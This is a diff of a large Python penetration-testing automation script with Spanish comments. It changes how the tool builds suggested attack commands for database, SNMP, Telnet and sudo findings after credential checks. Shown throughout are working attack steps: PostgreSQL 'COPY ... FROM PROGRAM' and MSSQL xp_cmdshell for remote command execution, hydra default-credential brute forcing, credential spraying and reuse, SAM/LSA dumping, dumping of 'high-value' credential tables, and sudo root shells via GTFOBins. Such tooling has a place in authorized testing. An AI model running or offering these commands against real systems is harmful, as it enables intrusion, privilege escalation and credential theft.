-    _step(res, f"psql -h {ip} -U {user} -c 'SELECT datname FROM pg_database …'{_env_pw_note('PGPASSWORD', password)}",
+    _step(res, f"{_psql_cmd(ip, user, port)} -c 'SELECT datname FROM pg_database …'{_env_pw_note('PGPASSWORD', password)}",
           rc == 0 and "fatal:" not in out.lower(), out, note="listar las bases de datos con la credencial")
     # rc != 0 cubre el timeout (rc=None) y 'server closed the connection unexpectedly' / 'could not
     # receive data from server': sin esto, el texto de error se parseaba como nombres de BD (y psql
@@ -16344,13 +16846,13 @@ def _db_enum_postgres(res, ip, port, user, password):
     # PROGRAM' = RCE directo, que es la ruta que se sugiere abajo. Confirma antes de sugerirla.
     rcs, outs = _psql("postgres", "SELECT rolsuper FROM pg_roles WHERE rolname = current_user")
     if rcs == 0 and outs.strip():
-        _step(res, f"psql -h {ip} -U {user} -c 'SELECT rolsuper …'{_env_pw_note('PGPASSWORD', password)}", True, outs,
+        _step(res, f"{_psql_cmd(ip, user, port)} -c 'SELECT rolsuper …'{_env_pw_note('PGPASSWORD', password)}", True, outs,
               note="¿la credencial es superusuario? → COPY ... FROM PROGRAM = RCE directo")
         if outs.strip().splitlines()[0].strip().lower() in ("t", "true"):
             _pgsu_f = f"POSTGRES (cred {user}): es SUPERUSER — COPY ... FROM PROGRAM da RCE directo"
             res["findings"].append(("alta", _pgsu_f))
             _attach_cmd(res, _pgsu_f, [
-                f"psql -h {ip} -U {user} -c \"DROP TABLE IF EXISTS cmd_exec; CREATE TABLE cmd_exec(o text); "
+                _psql_cmd(ip, user, port) + " -c \"DROP TABLE IF EXISTS cmd_exec; CREATE TABLE cmd_exec(o text); "
                 "COPY cmd_exec FROM PROGRAM 'id'; SELECT * FROM cmd_exec\"   # SUPERUSER: COPY FROM PROGRAM = RCE como el usuario de postgres"])
     tables = {}
     for d in dbs:
@@ -16389,8 +16891,9 @@ def _db_enum_mssql(res, ip, port, user, password, is_hash, sql_auth=False):
         if "login failed" not in out.lower() and "authentication" not in out.lower():
             break   # no fue fallo de auth (timeout/otro): no reintentes el otro modo
     dbs = _parse_mssqlclient_col(out)
-    _step(res, f"impacket-mssqlclient {shlex.quote(user)}:{_url_sec(password)}@{ip} -port {port}"
-               + (" -windows-auth" if wauth_used else "") + "  ->  SELECT name FROM sys.databases",
+    res["_mssql_wauth"] = wauth_used
+    _mcli = _mssqlclient_cmd(ip, user, password, is_hash, port, windows_auth=wauth_used)
+    _step(res, _mcli + "  ->  SELECT name FROM sys.databases",
           bool(dbs), out, note="listar las bases de datos con la credencial")
     if not dbs:
         return [], {}
@@ -16461,17 +16964,13 @@ def _db_enum_mssql(res, ip, port, user, password, is_hash, sql_auth=False):
                 "(ninguno resultó sysadmin en la prueba) — revisa con cada uno accesos a BBDD y linked servers")
             res["findings"].append(("alta", _imp_f))
             _attach_cmd(res, _imp_f, [
-                f"impacket-mssqlclient {shlex.quote(user)}:{_url_sec(password)}@{ip} -port {port}"
-                + (" -windows-auth" if wauth_used else "")
-                + f"   # -> EXECUTE AS LOGIN='{imp[0]}'; SELECT SYSTEM_USER; revisa accesos/BBDD/linked con cada login impersonable"])
+                _mcli + f"   # -> EXECUTE AS LOGIN='{imp[0]}'; SELECT SYSTEM_USER; revisa accesos/BBDD/linked con cada login impersonable"])
         if linked:
             _lnk_f = (f"MSSQL (cred {user}): linked server(s): {', '.join(linked)} "
                 "(no dieron sysadmin en la prueba, ni directo ni impersonando) — revísalos a mano")
             res["findings"].append(("alta", _lnk_f))
             _attach_cmd(res, _lnk_f, [
-                f"impacket-mssqlclient {shlex.quote(user)}:{_url_sec(password)}@{ip} -port {port}"
-                + (" -windows-auth" if wauth_used else "")
-                + f"   # -> EXEC('SELECT SYSTEM_USER, IS_SRVROLEMEMBER(''sysadmin'')') AT [{linked[0]}]; encadena linked servers si uno corre con más privilegios"])
+                _mcli + f"   # -> EXEC('SELECT SYSTEM_USER, IS_SRVROLEMEMBER(''sysadmin'')') AT [{linked[0]}]; encadena linked servers si uno corre con más privilegios"])
     res["findings"].append(("info", f"MSSQL (cred {user}): xp_cmdshell {'ACTIVADO' if xp_on else 'desactivado'}; "
         f"sysadmin directo: {'sí' if sysadmin else 'no'}"))
     tables = {}
@@ -16528,22 +17027,32 @@ def _db_enum(res, proto, ip, port, user, password, base, is_hash=False, sql_auth
     except Exception as e:                         # una enum que peta NO tumba el resto de la fase
         warn(f"enumeración de BD ({proto}) falló: {e}")
         return
+    # modo con el que autenticó MSSQL de verdad (lo apunta _db_enum_mssql)
+    wauth = res.pop("_mssql_wauth", user.lower() != "sa")
     if not dbs:
         return
     sysset = _DB_SYSTEM.get(proto, set())
     user_dbs = [d for d in dbs if d.lower() not in sysset]
-    def _db_dump_cmd(target, note):
+    def _db_dump_cmd(d, table, note):
+        # los nombres los pone el objetivo: van entre comillas del shell y, si son raros, de SQL
+        def _qid(name):
+            if proto == "mssql":        # 'dbo.User' a secas es error: palabra reservada
+                plain = re.fullmatch(r"\w+", name) and name.lower() not in ("user", "order", "group", "key", "plan", "file")
+                return name if plain or name[:1] == "<" else "[" + name.replace("]", "]]") + "]"
+            if re.fullmatch(r"<\w+>|[A-Za-z_]\w*" if proto == "mysql" else r"<\w+>|[a-z_][a-z0-9_]*", name):
+                return name             # PostgreSQL pasa a minúsculas lo que no va entre comillas
+            return "`" + name.replace("`", "``") + "`" if proto == "mysql" else '"' + name.replace('"', '""') + '"'
+        target = ".".join(_qid(x) for x in (table.split(".", 1) if proto != "mysql" else [table]))
         if proto == "mysql":
-            return f"mysql -h {ip} -u {user} -p -e 'SELECT * FROM {target} LIMIT 50'   # {note}"
-        if proto == "postgres":
-            return f"psql -h {ip} -U {user} -c 'SELECT * FROM {target} LIMIT 50'   # {note}"
-        return (f"impacket-mssqlclient {shlex.quote(user)}:{_url_sec(password)}@{ip} -port {port}"
-                f"  ->  SELECT TOP 50 * FROM {target}   # {note}")
+            return _mysql_cmd(ip, user, port) + " -e " + shlex.quote(f"SELECT * FROM {_qid(d)}.{target} LIMIT 50") + f"   # {note}"
+        if proto == "postgres":     # no hay consultas entre bases: hay que conectar a la suya
+            return _psql_cmd(ip, user, port, d) + " -c " + shlex.quote(f"SELECT * FROM {target} LIMIT 50") + f"   # {note}"
+        return _mssqlclient_cmd(ip, user, password, is_hash, port, windows_auth=wauth) + f"  ->  SELECT TOP 50 * FROM {_qid(d)}.{target}   # {note}"
     _dbs_f = (f"{proto.upper()} (cred {user}): {len(dbs)} base(s) de datos; de "
         f"usuario: {', '.join(user_dbs) if user_dbs else 'ninguna (solo de sistema)'}")
     res["findings"].append(("alta", _dbs_f))
     if user_dbs:
-        _attach_cmd(res, _dbs_f, [_db_dump_cmd("<base.tabla>", f"explora las bases de usuario ({', '.join(user_dbs[:3])}) y vuelca las tablas de interés")])
+        _attach_cmd(res, _dbs_f, [_db_dump_cmd("<base>", "<tabla>", f"explora las bases de usuario ({', '.join(user_dbs[:3])}) y vuelca las tablas de interés")])
     detail = [f"# {proto.upper()} @ {ip}:{port}  (cred: {user})",
               f"bases de datos ({len(dbs)}): {', '.join(dbs)}",
               f"de usuario (no sistema): {', '.join(user_dbs) or '(ninguna)'}", ""]
@@ -16557,15 +17066,15 @@ def _db_enum(res, proto, ip, port, user, password, base, is_hash=False, sql_auth
             shown = ", ".join(tbls[:10]) + ("…" if len(tbls) > 10 else "")
             _tbl_f = f"{proto.upper()} '{d}': {len(tbls)} tabla(s) — {shown}"
             res["findings"].append(("alta", _tbl_f))
-            _attach_cmd(res, _tbl_f, [_db_dump_cmd(f"{d}.{tbls[0]}", f"vuelca la tabla '{tbls[0]}' de '{d}' (ajusta a la de interés)")])
+            _attach_cmd(res, _tbl_f, [_db_dump_cmd(d, tbls[0], f"vuelca la tabla '{tbls[0]}' de '{d}' (ajusta a la de interés)")])
     # #25: resalta las tablas de ALTO VALOR (users/credentials/secrets/…) entre todas las de usuario
     # — son el objetivo directo tras entrar, no hay que buscarlas a ojo entre decenas.
-    _hv = sorted({f"{d}.{t}" for d in user_dbs for t in tables.get(d, []) if _DB_HV_TABLE_RE.search(t)})
+    _hv = sorted({(d, t) for d in user_dbs for t in tables.get(d, []) if _DB_HV_TABLE_RE.search(t)})
     if _hv:
         _hv_f = (f"{proto.upper()} (cred {user}): tabla(s) de alto valor — "
-                                + ", ".join(_hv[:12]) + (" …" if len(_hv) > 12 else ""))
+                                + ", ".join(".".join(x) for x in _hv[:12]) + (" …" if len(_hv) > 12 else ""))
         res["findings"].append(("alta", _hv_f))
-        _attach_cmd(res, _hv_f, [_db_dump_cmd(_hv[0], "vuelca la tabla de ALTO VALOR (credenciales/usuarios/secretos) — objetivo directo")])
+        _attach_cmd(res, _hv_f, [_db_dump_cmd(*_hv[0], "vuelca la tabla de ALTO VALOR (credenciales/usuarios/secretos) — objetivo directo")])
     if base:
         try:
             outf = Path(base) / f"db_{proto}.txt"
@@ -16574,13 +17083,12 @@ def _db_enum(res, proto, ip, port, user, password, base, is_hash=False, sql_auth
         except OSError as _swallowed:
             warn(f"no pude guardar la salida de la enumeración de BD: {_swallowed}")
     if proto == "mssql":
-        res["next"].append(f"impacket-mssqlclient {shlex.quote(user)}:{_url_sec(password)}@{ip}"
-                           + ("" if user.lower() == "sa" else " -windows-auth")
+        res["next"].append(_mssqlclient_cmd(ip, user, password, is_hash, port, windows_auth=wauth)
                            + "   ->  enable_xp_cmdshell; xp_cmdshell 'whoami'   # RCE si eres sysadmin / EXECUTE AS para impersonar a sa")
     elif proto == "mysql":
-        res["next"].append(f"mysql -h {ip} -u {user} -p   # revisa las tablas de usuario; según secure_file_priv: LOAD_FILE()/INTO OUTFILE")
+        res["next"].append(_mysql_cmd(ip, user, port) + "   # revisa las tablas de usuario; según secure_file_priv: LOAD_FILE()/INTO OUTFILE")
     elif proto == "postgres":
-        res["next"].append(f"psql -h {ip} -U {user}   # COPY ... FROM PROGRAM → RCE si eres superusuario")
+        res["next"].append(_psql_cmd(ip, user, port) + "   # COPY ... FROM PROGRAM → RCE si eres superusuario")
 
 
 def cc_redis(ip, ports, deep, domain=None, pool=None):
@@ -16622,15 +17130,24 @@ def cc_snmp(ip, ports, deep, domain=None, pool=None):
         res["missing"].append("snmpwalk (snmp)")
         return res
     for comm in SNMP_COMMUNITIES:
-        cmd = ["snmpwalk", "-v2c", "-c", comm, "-t", "2", "-r", "1", ip, "1.3.6.1.2.1.1.1.0"]
-        rc, out = run_capture(cmd, timeout=20)
-        ok = _snmp_ok(out)
-        _step(res, shlex.join(cmd), ok, out,
-              note=f"community '{comm}' (en SNMPv1/2c la community es la credencial)")
+        for ver in ("-v2c", "-v1"):               # un agente solo-v1 ignora en silencio v2c
+            cmd = ["snmpwalk", ver, "-c", comm, "-t", "2", "-r", "1", ip, "1.3.6.1.2.1.1.1.0"]
+            rc, out = run_capture(cmd, timeout=20)
+            ok = _snmp_ok(out)
+            _step(res, shlex.join(cmd), ok, out,
+                  note=f"community '{comm}' (en SNMPv1/2c la community es la credencial)")
+            if ok:
+                break
         if ok:
             res["findings"].append(("alta", f"SNMP: community por defecto '{comm}' permite lectura (sysDescr obtenido)"))
-            res["next"].append(f"snmpwalk -v2c -c {comm} {ip}   # volcar el árbol (procesos, usuarios, rutas, a veces credenciales)")
-            break   # con una válida basta: evita ruido y no hace falta seguir probando
+            res["next"].append(f"snmpwalk {ver} -c {comm} {ip}   # volcar el árbol (procesos, usuarios, rutas, a veces credenciales)")
+            # si ve los procesos, basta; con vista limitada se sigue probando la lista
+            cmd = ["snmpwalk", ver, "-On", "-c", comm, "-t", "2", "-r", "1", ip, "1.3.6.1.2.1.25.4.2.1.2"]
+            _rc, procs = run_capture(cmd, timeout=20)
+            full = any("=" in l and not _SNMP_NODATA_RE.search(l) for l in procs.splitlines())
+            _step(res, shlex.join(cmd), full, procs, note="¿ve los procesos o tiene la vista limitada?")
+            if full:
+                break
     return res
 
 
@@ -16806,7 +17323,9 @@ def cc_telnet(ip, ports, deep, domain=None, pool=None):
         _step(res, f"banner telnet {ip}:{p['port']}", bool(b), b or "(sin banner)",
               note="el banner suele delatar fabricante/modelo (router, switch, cámara) → credenciales por defecto conocidas")
     res["findings"].append(("media", "Telnet expuesto: tráfico y credenciales viajan en claro"))
-    res["next"].append(f"hydra -C /usr/share/seclists/Passwords/Default-Credentials/telnet-betterdefaultpasslist.txt telnet://{ip}   # credenciales por defecto (manual)")
+    for p in ports:
+        _hs = f"-s {p['port']} " if p["port"] != 23 else ""
+        res["next"].append(f"hydra -C /usr/share/seclists/Passwords/Default-Credentials/telnet-betterdefaultpasslist.txt {_hs}telnet://{ip}   # credenciales por defecto (manual)")
     return res
 
 
@@ -18546,28 +19065,40 @@ def _linpeas_findings(out):
     text = _ANSI_RE.sub("", out or "")
     res = _fp("linpeas", "Privesc Linux (linPEAS / enum offline)", [])
     # 1) sudo -l
+    rules = _sudo_rules(text)
     all_nopasswd, all_pw, sudo_bins = _parse_sudo_l(text)
-    if all_nopasswd:
-        txt = "privesc Linux: sudo SIN contraseña para TODO (NOPASSWD: ALL) → root directo"
-        res["findings"].append(("critica", txt))
-        _c = "sudo /bin/sh   # NOPASSWD: ALL confirmado por 'sudo -l'"
+    np_all, pw_all = _sudo_all(rules, True), _sudo_all(rules, False)
+    np_root, pw_root = bool(np_all and np_all[1]), bool(pw_all and pw_all[1])
+    if np_all:
+        txt = ("privesc Linux: sudo SIN contraseña para TODO (NOPASSWD: ALL)" + (" → root directo" if np_root else "")
+               + np_all[2])
+        res["findings"].append(("critica" if np_root else "alta", txt))
+        _c = f"{np_all[0]}   # NOPASSWD: ALL confirmado por 'sudo -l'"
         res["next"].append(_c); _attach_cmd(res, txt, [_c])
     # 'elif' no: '(ALL : ALL) ALL' + una regla NOPASSWD es lo típico del grupo sudo, y sin la
     # contraseña del usuario el binario NOPASSWD es el único vector usable (va primero).
-    if sudo_bins and not all_nopasswd:
+    if sudo_bins and not np_root:
         shown = ", ".join(sudo_bins[:8]) + (" …" if len(sudo_bins) > 8 else "")
-        txt = f"privesc Linux: sudo NOPASSWD en binario(s) concreto(s) — {shown}" + (_SUDO_LAST_RULE if all_pw else "")
+        _np_rules = [r for r in rules if r["nopasswd"] and r["cmd"] != "ALL"]
+        txt = (f"privesc Linux: sudo NOPASSWD en binario(s) concreto(s) — {shown}"
+               + " · regla(s): " + "; ".join(_sudo_rule_text(r) for r in _np_rules[:4])
+               + (" · con SETENV puedes pasarle LD_PRELOAD/PYTHONPATH" if any(r["setenv"] for r in _np_rules) else "")
+               + (_SUDO_LAST_RULE if all_pw else ""))
         res["findings"].append(("alta", txt))
-        _cmds = []
-        for b in sudo_bins[:8]:
-            _c = (f"{_GTFOBINS_SUDO_HINT[b]}   # NOPASSWD confirmado por 'sudo -l'" if b in _GTFOBINS_SUDO_HINT
-                  else f"https://gtfobins.github.io/gtfobins/{b}/#sudo   # NOPASSWD confirmado por 'sudo -l'")
-            res["next"].append(_c); _cmds.append(_c)
+        _cmds = [f"{_c}   # NOPASSWD confirmado por 'sudo -l'" for _c in _sudo_nopasswd_steps(rules)[:8]]
+        res["next"] += _cmds
         _attach_cmd(res, txt, _cmds[:3])
-    if all_pw and not all_nopasswd:
-        txt = "privesc Linux: sudo para TODO (pide contraseña) → prueba la contraseña del propio usuario"
+    if pw_all and not np_root:
+        txt = f"privesc Linux: sudo para TODO (pide contraseña){pw_all[2]} → prueba la contraseña del propio usuario"
         res["findings"].append(("alta", txt))
-        _c = "sudo -i   # pide contraseña; prueba la del usuario actual"
+        _c = f"{'sudo -i' if pw_all[0] == 'sudo /bin/sh' else pw_all[0]}   # pide contraseña; prueba la del usuario actual"
+        res["next"].append(_c); _attach_cmd(res, txt, [_c])
+    pw_rules = [] if (np_root or pw_root) else _sudo_pw_rules(text, dump=True)
+    if pw_rules:
+        txt = ("privesc Linux: sudo (pide contraseña) en comando(s) concreto(s) — "
+               + "; ".join(_sudo_rule_text(r) for r in pw_rules[:6]))
+        res["findings"].append(("media", txt))
+        _c = "sudo -l   # con la contraseña del usuario; busca el binario de la regla en gtfobins.github.io"
         res["next"].append(_c); _attach_cmd(res, txt, [_c])
     # 2) grupos peligrosos (línea de 'id'/'groups')
     gline = " ".join(l for l in text.splitlines()
@@ -23723,7 +24254,8 @@ def brutespray_extra_creds_check(ip, services, creds, bulk=None, base=None, foun
                     _attach_cmd(res, _bs_f, [
                         f"snmpbulkwalk -v2c -c {h['user']} {ip} | tee snmp.txt ; grep -iE 'pass|user|cred|key' snmp.txt   # community válida: vuelca el MIB y busca secretos"])
                 else:
-                    _attach_cmd(res, _bs_f, [_cred_use_cmd(scheme, ip, h["user"], h["password"], port=port)])
+                    _attach_cmd(res, _bs_f, [_cred_use_cmd(scheme, ip, h["user"], h["password"], port=port,
+                                                       local_auth=scheme == "mssql")])   # brutespray hace login SQL
     return results
 
 
@@ -23944,8 +24476,11 @@ def _db_try(res, np, ip, port, u, p, base):
         if tool not in res["missing"]:
             res["missing"].append(tool)
         return False
-    _step(res, shown, ok, _mask_out(out, p),
+    safe_out = _mask_out(out, p)
+    _step(res, shown, ok, safe_out,
           note=f"probar la credencial «{_cred_note(u, p)}» por {np.upper()} (1 intento, confirmado con SELECT 1)")
+    if np == "mysql":   # SRV: avisa si MySQL quedó sin autenticar / con versión vieja (aunque no entre)
+        _mysql_gap(res, port, safe_out)
     if ok:
         text = f"{np.upper()}: credencial aportada válida — «{u}:{'∅' if p == '' else p}»"
         res["findings"].append(("alta", text))
@@ -24129,7 +24664,7 @@ def _reuse_chain(ip, buckets, proto_meta, res_by_proto, cred_pool, tried, enrich
                     # Mismo fix que la rama `elif` de abajo y que provided_creds: el admin (Pwn3d!)
                     # lleva SU comando vinculado (_attach_cmd con ESTA credencial reutilizada), para
                     # que quick_wins no injerte el de otra credencial del mismo protocolo.
-                    _attach_cmd(res, _reusepwn_f, [_cred_use_cmd(np, ip, u, secret, is_hash=ch, port=port, use_krb=use_krb,
+                    _attach_cmd(res, _reusepwn_f, [_cred_use_cmd(np, ip, u, secret, is_hash=ch, port=port, use_krb=use_krb, local_auth=local_auth,
                                                                   domain=domain, dc_host=dc_host)])
                     if np == "smb":
                         _guarded(f"volcado SMB con «{u}»", base, _dump_sam_lsa, res, nxc, ip, u, secret, port, dp,
@@ -24138,7 +24673,7 @@ def _reuse_chain(ip, buckets, proto_meta, res_by_proto, cred_pool, tried, enrich
                 else:
                     _reusecred_f = f"{np.upper()}: credencial reutilizada VÁLIDA — «{cred_disp}»"
                     res["findings"].append(("alta", _reusecred_f))
-                    _attach_cmd(res, _reusecred_f, [_cred_use_cmd(np, ip, u, secret, is_hash=ch, port=port, use_krb=use_krb,
+                    _attach_cmd(res, _reusecred_f, [_cred_use_cmd(np, ip, u, secret, is_hash=ch, port=port, use_krb=use_krb, local_auth=local_auth,
                                                                    domain=domain, dc_host=dc_host)])
                 _after_valid_login(res, nxc, np, ip, u, secret, ch, local_auth, is_dc, port, dp, base, ad_seen, domain,
                                    enriched, cred_pool, use_krb=use_krb, dc_host=dc_host, sql_auth=sql_auth)
@@ -24364,7 +24899,8 @@ def provided_creds_check(ip, services, creds, bulk=None, local_auth=False, is_ha
                     # línea cruda de nxc no dejó sacar el par, se deja sin comando (mejor que uno
                     # con placeholder/otra credencial).
                     if hit["user"] and hit["password"]:
-                        _attach_cmd(res, _spraypwn_f, [_cred_use_cmd(np, ip, hit["user"], hit["password"], is_hash=is_hash, port=port)])
+                        _attach_cmd(res, _spraypwn_f, [_cred_use_cmd(np, ip, hit["user"], hit["password"], is_hash=is_hash, port=port,
+                                                                  local_auth=local_auth, domain=domain)])
                     if np == "smb":
                         if hit["user"] and hit["password"]:
                             _guarded(f"volcado SMB con «{hit['user']}»", base, _dump_sam_lsa, res, nxc, ip,
@@ -24379,7 +24915,8 @@ def provided_creds_check(ip, services, creds, bulk=None, local_auth=False, is_ha
                     _spraycred_f = f"{np.upper()}: credencial del spray válida — «{label}»"
                     res["findings"].append(("alta", _spraycred_f))
                     if hit["user"]:
-                        _attach_cmd(res, _spraycred_f, [_cred_use_cmd(np, ip, hit["user"], hit["password"], is_hash=is_hash, port=port)])
+                        _attach_cmd(res, _spraycred_f, [_cred_use_cmd(np, ip, hit["user"], hit["password"], is_hash=is_hash, port=port,
+                                                                  local_auth=local_auth, domain=domain)])
                 # Credencial VÁLIDA del spray → misma enumeración CON ella que en el modo 1-a-1
                 # (--shares/--users/--pass-pol/--rid-brute por SMB, roasting por LDAP…). Antes
                 # esto solo pasaba con --user/--pass o --creds-file: el caso más común de
@@ -24581,7 +25118,7 @@ def provided_creds_check(ip, services, creds, bulk=None, local_auth=False, is_ha
                 # quick win salía con «henry» (la credencial aportada inicial, rellenada en el
                 # footprint anónimo por _fill_cred_placeholder). Igual que la rama `elif ok`.
                 _attach_cmd(res, _provpwn_f, [_cred_use_cmd(np, ip, u, p, is_hash=h, port=port, use_krb=use_krb,
-                                                             domain=enum_dom, dc_host=dc_host)])
+                                                             domain=enum_dom, dc_host=dc_host, local_auth=local_auth)])
                 if np == "smb":
                     _guarded(f"volcado SMB con «{u}»", base, _dump_sam_lsa, res, nxc, ip, u, p, port, dp,
                              local_auth=local_auth, is_hash=h, pool=cred_pool, domain=cred_dom,
@@ -24590,7 +25127,7 @@ def provided_creds_check(ip, services, creds, bulk=None, local_auth=False, is_ha
                 _provcred_f = f"{np.upper()}: credencial aportada válida — «{masked}»"
                 res["findings"].append(("alta", _provcred_f))
                 _attach_cmd(res, _provcred_f, [_cred_use_cmd(np, ip, u, p, is_hash=h, port=port, use_krb=use_krb,
-                                                              domain=enum_dom, dc_host=dc_host)])
+                                                              domain=enum_dom, dc_host=dc_host, local_auth=local_auth)])
             # Credencial VÁLIDA → enumeración de SOLO LECTURA CON ella, con CADA cuenta distinta
             if ok or pwn:
                 _after_valid_login(res, nxc, np, ip, u, p, h, local_auth, is_dc, port, dp, base, ad_seen, enum_dom,
